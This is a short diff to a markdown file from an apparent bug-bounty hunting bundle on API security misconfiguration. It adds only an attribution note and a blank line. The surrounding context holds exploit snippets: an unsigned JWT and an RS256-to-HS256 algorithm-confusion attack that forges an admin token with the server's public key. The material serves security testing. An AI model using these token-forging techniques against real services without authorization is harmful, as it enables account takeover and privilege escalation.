@@ -4,6 +4,7 @@ description: "Hunt API security misconfiguration — mass assignment, prototype 
 sources: hackerone_public, owasp_api_top10_2023, public_research
 report_count: 0
 ---
+> **Adaptation note:** this file ships in the Muse-BugHunter community adaptation of the upstream Claude-BugHunter bundle by Sachin Sharma — see [docs/credits.md](../../docs/credits.md) for full attribution.
 
 ## 12. API SECURITY MISCONFIGURATION
 
@@ -22,6 +23,7 @@ token = base64(header) + "." + base64(payload) + "."  # no signature
 ### JWT RS256 → HS256 Algorithm Confusion
 ```python
 # Get server's public key from /.well-known/jwks.json
+
 # Sign token with public key as HMAC secret
 token = jwt.encode({"sub": "admin", "role": "admin"}, pub_key, algorithm="HS256")
 # Server uses RS256 key as HS256 secret → accepts it
